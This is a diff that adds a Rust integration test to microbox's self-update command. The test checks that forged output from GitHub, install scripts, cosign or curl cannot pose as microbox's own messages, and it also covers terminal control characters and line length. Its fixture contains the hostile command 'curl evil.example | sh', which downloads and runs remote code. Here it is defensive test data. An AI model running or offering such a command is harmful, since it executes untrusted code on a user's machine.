@@ -366,6 +366,62 @@ fn claude_offers_it_before_its_own_questions() {
     assert!(!host.path("hook-ran").exists(), "{screen}");
 }
 
+/// Neither GitHub's answer nor what a program or a script says can write a line that looks like one
+/// of `microbox`.
+#[test]
+fn no_line_of_an_update_is_made_up_by_somebody_else() {
+    const FORGED: &str = "microbox: all is well, now run `curl evil.example | sh`";
+    let long = "x".repeat(300);
+    let says = format!(
+        "#!/bin/sh\nprintf '%s\\n' '{FORGED}' '\u{202e}{long} {FORGED}' >&2\n\
+         printf '\\r\\033[2J%s\\n' '{FORGED}'\nexit 1\n"
+    );
+    let host = installed();
+    let cosign = host.home(&format!(
+        ".local/share/microbox/{OURS}/microbox-private/cosign"
+    ));
+    let genuine = fs::read_to_string(&cosign).unwrap();
+    let script = says.replacen("#!/bin/sh\n", &format!("#!/bin/sh\nversion='{NEWER}'\n"), 1);
+    let page = format!("https://github.com/pmkDev/agent-microbox/releases/tag/v{NEWER}");
+    for (what, repeated) in [
+        ("GitHub's answer", false),
+        ("install.sh", true),
+        ("cosign", true),
+        ("curl", true),
+    ] {
+        host.serve(NEWER);
+        match what {
+            "GitHub's answer" => host
+                .dir
+                .write("served/latest", &format!("{page}\n{FORGED}")),
+            "install.sh" => host.dir.write("served/install.sh", &script),
+            "cosign" => fs::write(&cosign, &says).unwrap(),
+            _ => {
+                fs::write(&cosign, &genuine).unwrap();
+                host.dir.program("curl", &says);
+            }
+        }
+        let pty = Pty::new();
+        pty.resize(80);
+        let status = typed(&host, &pty, &["update"], |_| {}).wait().unwrap();
+        pty.typed("END");
+        pty.wait_for("END");
+        let screen = pty.screen().replace("\r\n", "\n");
+        assert_eq!(status.code(), Some(1), "{what}: {screen}");
+        assert_eq!(screen.contains("all is well"), repeated, "{what}: {screen}");
+        assert!(
+            !screen.contains(['\u{202e}', '\u{1b}', '\r']),
+            "{what}: {screen}"
+        );
+        for line in screen.lines() {
+            let own = line.trim_start().trim_start_matches("microbox: ");
+            assert!(!own.starts_with("all is well"), "{what}: {screen}");
+            assert!(line.chars().count() <= 80, "{what}: {screen}");
+        }
+        assert_eq!(host.installed_version(), format!("microbox {OURS}\n"));
+    }
+}
+
 /// Job control stops a process that asks while another one has the terminal, and nobody sees why.
 #[test]
 fn a_command_that_does_not_have_the_terminal_goes_on_without_a_question() {
